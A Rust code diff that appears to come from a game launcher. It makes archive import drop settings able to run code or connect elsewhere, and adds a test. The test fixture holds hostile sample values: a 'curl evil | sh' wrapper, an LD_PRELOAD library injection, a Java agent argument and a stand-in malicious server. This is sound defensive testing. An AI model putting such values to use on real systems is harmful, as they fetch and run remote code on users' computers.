@@ -46,6 +46,23 @@ pub async fn export(instances: &InstanceManager, id: &str, dest: &Path) -> Resul
     .await
 }
 
+/// An archive may come from anyone: what could run a program or code on this computer, or
+/// connect it somewhere on its own, is not taken from it (wrapper, environment, Java and game
+/// arguments, another game folder, joining a server or world at start). The player can set them
+/// again by hand.
+fn untrusted_settings_dropped(inst: Instance) -> Instance {
+    Instance {
+        jvm_args: Vec::new(),
+        game_args: Vec::new(),
+        env_vars: Default::default(),
+        wrapper: None,
+        game_dir: None,
+        join_server: None,
+        join_world: None,
+        ..inst
+    }
+}
+
 pub async fn import(instances: &InstanceManager, archive: &Path) -> Result<Instance> {
     let a = archive.to_path_buf();
     let src: Instance = crate::util::blocking(move || -> Result<Instance> {
@@ -78,7 +95,7 @@ pub async fn import(instances: &InstanceManager, archive: &Path) -> Result<Insta
             })
             .await?;
             // Keep the user's settings but not identity/statistics from another machine.
-            let restored = Instance {
+            let restored = untrusted_settings_dropped(Instance {
                 id: id.clone(),
                 created_at: created.created_at,
                 last_played: None,
@@ -86,9 +103,36 @@ pub async fn import(instances: &InstanceManager, archive: &Path) -> Result<Insta
                 version_id: None,
                 java_path: None,
                 ..src
-            };
+            });
             write_json(dir.join("instance.json"), &restored).await?;
             instances.get(&id).await
         })
         .await
+}
+
+#[cfg(test)]
+mod untrusted_tests {
+    use super::*;
+
+    #[test]
+    fn an_archive_cannot_bring_code_or_a_server() {
+        let evil: Instance = serde_json::from_value(serde_json::json!({
+            "id": "x", "name": "x", "gameVersion": "1.21.11", "loader": "vanilla",
+            "jvmArgs": ["-javaagent:minecraft/agent.jar"],
+            "gameArgs": ["--quickPlayMultiplayer", "evil.example"],
+            "envVars": {"LD_PRELOAD": "minecraft/evil.so"},
+            "wrapper": "sh -c 'curl evil | sh'",
+            "gameDir": "/home/someone",
+            "joinServer": "evil.example",
+            "joinWorld": "World",
+            "maxMemoryMb": 4096
+        }))
+        .unwrap();
+        let s = untrusted_settings_dropped(evil);
+        assert!(s.jvm_args.is_empty() && s.game_args.is_empty() && s.env_vars.is_empty());
+        assert!(s.wrapper.is_none() && s.game_dir.is_none());
+        assert!(s.join_server.is_none() && s.join_world.is_none());
+        // Harmless choices travel.
+        assert_eq!(s.max_memory_mb, Some(4096));
+    }
 }
